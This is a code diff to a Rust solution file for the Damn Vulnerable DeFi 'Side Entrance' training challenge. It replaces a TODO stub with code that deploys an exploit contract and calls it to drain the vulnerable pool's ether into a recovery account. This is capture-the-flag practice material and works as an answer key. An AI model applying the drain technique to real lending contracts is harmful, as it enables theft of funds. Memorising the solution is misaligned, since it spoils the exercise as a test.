@@ -1,13 +1,15 @@
-//! Solution scaffold for DVD — Side Entrance.
+//! Damn Vulnerable DeFi — Side Entrance.
 //!
-//! Goal: Empty the pool and send its 1,000 ETH to the recovery account
-//! (target.recovery).
-//!
-//! Contract (including its borrower interface):
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/side-entrance/SideEntranceLenderPool.sol
+//! Empty the pool into the recovery account.
 
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::side_entrance::*;
+
+alloy::sol!(
+    #[sol(rpc)]
+    DvdExploits,
+    "out/DvdExploits.sol/DvdExploits.json"
+);
 
 pub struct Exploit;
 
@@ -20,8 +22,15 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let setup = crate::clanker::roles()?;
+        DvdExploits::deploy(setup.provider().clone())
+            .await?
+            .sideEntrance(target.address, target.recovery)
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
         Ok(())
     }
 }
